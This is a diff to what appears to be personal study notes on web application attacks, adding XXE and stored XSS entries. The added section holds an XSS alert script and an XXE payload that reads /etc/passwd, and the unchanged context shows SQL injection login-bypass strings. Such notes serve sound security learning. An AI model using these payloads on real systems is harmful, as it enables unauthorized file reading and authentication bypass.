@@ -32,7 +32,9 @@ Source: <https://www.aldeid.com/wiki/Web-applications-attacks>
 
 ### Injections & inclusions
 
+- XXE
 - Cross Site Scripting (XSS)
+  - Stored XSS
 - Cross Site Request Forgery (CSRF or XSRF)
 - Cross Site Tracing (XST)
 - Local File Inclusion (LFI)
@@ -43,10 +45,10 @@ Source: <https://www.aldeid.com/wiki/Web-applications-attacks>
 
 ### Information exposure
 
-- HTML comments inspection]]
+- HTML comments inspection
 - Display errors]]
-- Exceptions exploitation]]
-- Configuration weaknesses]]
+- Exceptions exploitation
+- Configuration weaknesses
 
 ### Authentication, sessions & cookies
 
@@ -87,9 +89,40 @@ Source: <https://sechow.com/bricks/docs/login-1.html>
 | `' or ' 1=1` | `' or ' 1=1` | `SELECT * FROM users WHERE name='' or ' 1=1' and password='' or ' 1=1'` |
 | `1' or 1=1 -- -` | `blah` | `SELECT * FROM users WHERE name='1' or 1=1 -- -' and password='blah'` |
 
+## Stored XXS
+
+A nice playground on TryHackMe: <https://tryhackme.com/room/xss>
+
+A script that is stored into the database. Each user visiting the website will execute the script.
+
+````javascript
+<script>alert("Warning!!!")</script>
+````
+
+## XXE payload
+
+Display whatever data we want to display. In this example it will print out `falcon feast`.
+
+````xml
+<!DOCTYPE replace [<!ENTITY name "feast"> ]>
+ <userInfo>
+  <firstName>falcon</firstName>
+  <lastName>&name;</lastName>
+ </userInfo>
+````
+
+Display the content of a file on the system. In this example the `/etc/passwd` file on a Linux system.
+
+````xml
+<?xml version="1.0"?>
+<!DOCTYPE root [<!ENTITY read SYSTEM 'file:///etc/passwd'>]>
+<root>&read;</root>
+````
+
 ## Resources
 
 - [OWASP Top 10](https://owasp.org/www-project-top-ten/) Application Security Risks
 - [CWE/SANS TOP 25 Most Dangerous Software Errors](https://www.sans.org/top25-software-errors/)
 - [Mitre - 2021 CWE Top 25 Most Dangerous Software Weaknesses](https://cwe.mitre.org/top25/archive/2021/2021_cwe_top25.html)
 - `[STRIDE]` and `[DREAD]`
+- [PayloadAllThinkgs - LFI examples](https://github.com/cyberheartmi9/PayloadsAllTheThings/tree/master/File%20Inclusion%20-%20Path%20Traversal#basic-lfi-null-byte-double-encoding-and-other-tricks)
